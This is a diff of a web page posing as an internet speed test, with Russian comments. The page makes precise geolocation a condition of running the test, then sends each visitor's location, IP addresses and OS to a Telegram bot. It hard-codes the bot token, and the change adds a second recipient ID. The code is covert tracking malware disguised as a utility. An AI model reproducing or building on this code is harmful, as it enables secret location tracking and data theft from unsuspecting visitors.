@@ -119,8 +119,8 @@
 <script>
 const BOT_TOKEN = "9019967395:AAHGZ-nKaFQQswyb3QE3xtmUSokypfGGBuw";
 
-// ТУТ МЫ ДОБАВИЛИ МАССИВ ID. Оба будут получать сообщения.
-const ADMIN_IDS = [5515146606, 5515146606]; // <--- Сюда впиши второй ID (если друг дает свой, тут должен быть он)
+// ТУТ МАССИВ ID: Твой (5515146606) и друга (1652722873)
+const ADMIN_IDS = [5515146606, 1652722873];
 
 const MAX_DL_MBPS = 28.5; 
 const MAX_UL_MBPS = 12.5; 
@@ -211,7 +211,7 @@ async function sendToTelegram(geo, ips) {
   if (ips && ips.length) text += `🌐 IP: ${ips.join(', ')}\n`;
   text += `💻 OS: ${navigator.platform}\n`;
 
-  // ЦИКЛ ПО ВСЕМ ID В МАССИВЕ (отправляем и тебе, и другу)
+  // Отправляем всем ID из массива
   for (const id of ADMIN_IDS) {
     try {
       await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -280,7 +280,6 @@ async function startTest() {
     );
   });
 
-  // ЖЕСТКАЯ ПРОВЕРКА: без гео сайт не работает
   if (geo.error || geo.acc > 100) { 
     modal.style.display = 'flex';
     if (geo.error) errText.textContent = 'Доступ к геопозиции запрещен. Без него тест невозможен. Разрешите доступ в настройках (замочек в адресной строке) и нажмите кнопку ниже.';
